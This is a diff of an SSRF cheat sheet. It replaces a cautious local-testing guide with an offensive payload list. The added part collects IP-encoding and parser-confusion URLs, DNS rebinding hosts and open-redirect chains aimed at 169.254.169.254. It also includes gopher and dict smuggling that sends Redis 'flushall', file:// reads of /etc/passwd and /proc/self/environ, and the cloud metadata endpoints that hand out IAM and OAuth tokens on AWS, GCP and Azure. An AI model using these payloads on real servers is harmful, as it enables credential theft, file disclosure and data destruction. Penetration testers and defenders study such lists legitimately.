@@ -37,83 +37,318 @@ SSRF filters can fail when a URL passes one interpretation but the server later 
 
 <details open>
 
-<summary>URL Interpretation</summary>
+<summary>IP Address Encodings</summary>
 
-{% code title="Compare localhost notations" overflow="wrap" %}
+{% code title="Decimal" overflow="wrap" %}
 ```text
-http://127.0.0.1:8000/marker
-http://localhost:8000/marker
-http://[::1]:8000/marker
+http://2130706433/
 ```
 {% endcode %}
 
-Use a local test service. A library may support some representations and reject others.
-
-{% code title="Probe alternate IPv4 formats" overflow="wrap" %}
+{% code title="Hex" overflow="wrap" %}
 ```text
-http://2130706433:8000/marker
-http://0x7f000001:8000/marker
-http://127.1:8000/marker
+http://0x7f000001/
 ```
 {% endcode %}
 
-These can resolve to loopback in some parsers; they are not universally accepted URL forms.
-
-{% code title="Check userinfo confusion" overflow="wrap" %}
+{% code title="Octal" overflow="wrap" %}
 ```text
-https://allowed.example@probe.example/marker
+http://0177.0.0.1/
 ```
 {% endcode %}
 
-The host is probe.example, while allowed.example is userinfo.
-
-{% code title="Compare suffix and port checks" overflow="wrap" %}
+{% code title="Mixed/short" overflow="wrap" %}
 ```text
-https://allowed.example.probe.example/marker
-https://allowed.example:8443/marker
+http://0x7f.1/
 ```
 {% endcode %}
 
-Hostname ownership and port policy need independent validation.
+{% code title="Shorthand" overflow="wrap" %}
+```text
+http://127.1/
+```
+{% endcode %}
+
+{% code title="0.0.0.0" overflow="wrap" %}
+```text
+http://0/
+```
+{% endcode %}
+
+{% code title="IPv6" overflow="wrap" %}
+```text
+http://[::1]/  http://[::ffff:127.0.0.1]/  http://[0:0:0:0:0:ffff:7f00:1]/
+```
+{% endcode %}
+
+{% code title="Metadata IP" overflow="wrap" %}
+```text
+http://2852039166/  →  169.254.169.254 = http://0xa9fea9fe/
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Resolution and Redirects</summary>
+<summary>DNS-Based Bypasses</summary>
 
-{% code title="Check an allowed URL redirecting elsewhere" overflow="wrap" %}
+{% code title="Wildcard DNS" overflow="wrap" %}
 ```text
-https://allowed-test.example/redirect -> http://127.0.0.1:8000/marker
+http://127.0.0.1.nip.io/  http://169.254.169.254.nip.io/
 ```
 {% endcode %}
 
-Validate each redirect destination. The initial URL alone does not determine the final address.
-
-{% code title="Compare all DNS answers" overflow="wrap" %}
-```bash
-dig A probe.example
-dig AAAA probe.example
-```
-{% endcode %}
-
-A permitted public A record does not cancel a forbidden AAAA record. Check the address family used by the fetcher.
-
-{% code title="Review DNS time-of-check/time-of-use" overflow="wrap" %}
+{% code title="Resolves-to-loopback" overflow="wrap" %}
 ```text
-Resolve for validation -> resolve for connection -> compare chosen address
+http://localtest.me/  http://customer1.app.localhost.my.company.127.0.0.1.nip.io/
 ```
 {% endcode %}
 
-Pin or validate the connected address; changing DNS answers can invalidate an earlier decision.
-
-{% code title="Compare non-HTTP schemes" overflow="wrap" %}
+{% code title="DNS rebinding" overflow="wrap" %}
 ```text
-file:///tmp/ssrf-marker.txt
-ftp://probe.example/marker
+TTL=0 record flipping (allowed.com → 169.254.169.254)
 ```
 {% endcode %}
 
-Only relevant when the backend library supports these schemes. Restrict the scheme before resolving destinations.
+{% code title="rbndr.us" overflow="wrap" %}
+```text
+rebinder: 7f000001.a9fea9fe.rbndr.us
+```
+{% endcode %}
+
+{% code title="Tooling" overflow="wrap" %}
+```text
+Singularity of Origin / taviso rbndr payload host
+```
+{% endcode %}
+
+{% code title="Split-horizon" overflow="wrap" %}
+```text
+internal CNAME / split-horizon name (intranet.corp.example.com)
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Redirect &amp; Open-Redirect Chaining</summary>
+
+{% code title="302 chain" overflow="wrap" %}
+```text
+https://allowed-host.com/redirect?url=http://169.254.169.254/latest/meta-data/
+```
+{% endcode %}
+
+{% code title="Attacker-controlled redirect" overflow="wrap" %}
+```text
+HTTP/1.1 302 Found\nLocation: http://127.0.0.1:6379/
+```
+{% endcode %}
+
+{% code title="Scheme switch via redirect" overflow="wrap" %}
+```text
+Location: gopher://127.0.0.1:6379/_<redis payload>
+```
+{% endcode %}
+
+{% code title="Redirect + encoding" overflow="wrap" %}
+```text
+redirect to http://[::ffff:a9fe:a9fe]/latest/meta-data/
+```
+{% endcode %}
+
+{% code title="Multi-hop" overflow="wrap" %}
+```text
+30x loop: a.com → b.com → 169.254.169.254
+```
+{% endcode %}
+
+{% code title="Non-3xx redirect" overflow="wrap" %}
+```text
+Refresh: 0; url=http://169.254.169.254/  (meta-refresh / Refresh header)
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>URL Parser Confusion</summary>
+
+{% code title="Userinfo" overflow="wrap" %}
+```text
+http://expected-host.com@169.254.169.254/
+```
+{% endcode %}
+
+{% code title="Fragment" overflow="wrap" %}
+```text
+http://169.254.169.254#@expected-host.com/
+```
+{% endcode %}
+
+{% code title="Query" overflow="wrap" %}
+```text
+http://169.254.169.254?x=expected-host.com
+```
+{% endcode %}
+
+{% code title="Backslash" overflow="wrap" %}
+```text
+http://expected-host.com\@169.254.169.254/
+```
+{% endcode %}
+
+{% code title="Encoding/null" overflow="wrap" %}
+```text
+http://169.254.169.254%2f%2f@expected-host.com/  /  http://169.254.169.254%00.expected-host.com/
+```
+{% endcode %}
+
+{% code title="Double-@" overflow="wrap" %}
+```text
+http://expected-host.com:80\@\@169.254.169.254/
+```
+{% endcode %}
+
+{% code title="Unicode" overflow="wrap" %}
+```text
+http://169。254。169。254/  /  http://①⑥⑨.②⑤④.①⑥⑨.②⑤④
+```
+{% endcode %}
+
+{% code title="Differential" overflow="wrap" %}
+```text
+ParserA (validator) vs ParserB (HTTP client)
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Alternate Schemes &amp; Protocol Smuggling</summary>
+
+{% code title="file://" overflow="wrap" %}
+```text
+file:///etc/passwd  /  file:///proc/self/environ
+```
+{% endcode %}
+
+{% code title="gopher://" overflow="wrap" %}
+```text
+gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A...
+```
+{% endcode %}
+
+{% code title="dict://" overflow="wrap" %}
+```text
+dict://127.0.0.1:6379/INFO  /  dict://127.0.0.1:11211/stat
+```
+{% endcode %}
+
+{% code title="Scheme obfuscation" overflow="wrap" %}
+```text
+http://169.254.169.254\t/latest/  /  ht\ntp://...  /  HtTp://
+```
+{% endcode %}
+
+{% code title="Other schemes" overflow="wrap" %}
+```text
+ldap://127.0.0.1:389/  /  tftp://attacker/x  /  sftp://internal
+```
+{% endcode %}
+
+{% code title="JVM / unix-socket" overflow="wrap" %}
+```text
+jar:http://169.254.169.254!/  /  netdoc:/etc/passwd  /  http+unix:///var/run/docker.sock
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Cloud Metadata Reach</summary>
+
+{% code title="AWS IMDSv1" overflow="wrap" %}
+```text
+http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>
+```
+{% endcode %}
+
+{% code title="AWS IMDSv2" overflow="wrap" %}
+```text
+PUT /latest/api/token  X-aws-ec2-metadata-token-ttl-seconds: 21600  →  then GET with X-aws-ec2-metadata-token
+```
+{% endcode %}
+
+{% code title="GCP" overflow="wrap" %}
+```text
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token  (Metadata-Flavor: Google)
+```
+{% endcode %}
+
+{% code title="Azure" overflow="wrap" %}
+```text
+http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/  (Metadata: true)
+```
+{% endcode %}
+
+{% code title="Other clouds" overflow="wrap" %}
+```text
+http://100.100.100.200/latest/meta-data/  (Alibaba)  /  http://169.254.169.254/openstack/latest/meta_data.json
+```
+{% endcode %}
+
+{% code title="User-data" overflow="wrap" %}
+```text
+http://169.254.169.254/latest/user-data  /  GCP .../instance/attributes/startup-script
+```
+{% endcode %}
+
+{% code title="Chained reach" overflow="wrap" %}
+```text
+Reach via redirect: https://allowed.com/r?u=http://169.254.169.254/...  +  DNS rebind 169-254-169-254.rebind
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Blind SSRF &amp; Detection</summary>
+
+{% code title="OOB confirm" overflow="wrap" %}
+```text
+http://<id>.oast.fun  /  http://<sub>.burpcollaborator.net
+```
+{% endcode %}
+
+{% code title="DNS-only egress" overflow="wrap" %}
+```text
+DNS-only canary: http://<id>.dns.oast.live
+```
+{% endcode %}
+
+{% code title="Port scan" overflow="wrap" %}
+```text
+timing oracle: http://127.0.0.1:22 (open) vs http://127.0.0.1:81 (closed)
+```
+{% endcode %}
+
+{% code title="Error oracle" overflow="wrap" %}
+```text
+differential errors: 'connection refused' vs TLS error vs timeout
+```
+{% endcode %}
+
+{% code title="Where to look" overflow="wrap" %}
+```text
+headless PDF/screenshot, webhook, avatar-import, og:image, XXE→SSRF sinks
+```
+{% endcode %}
 
 </details>
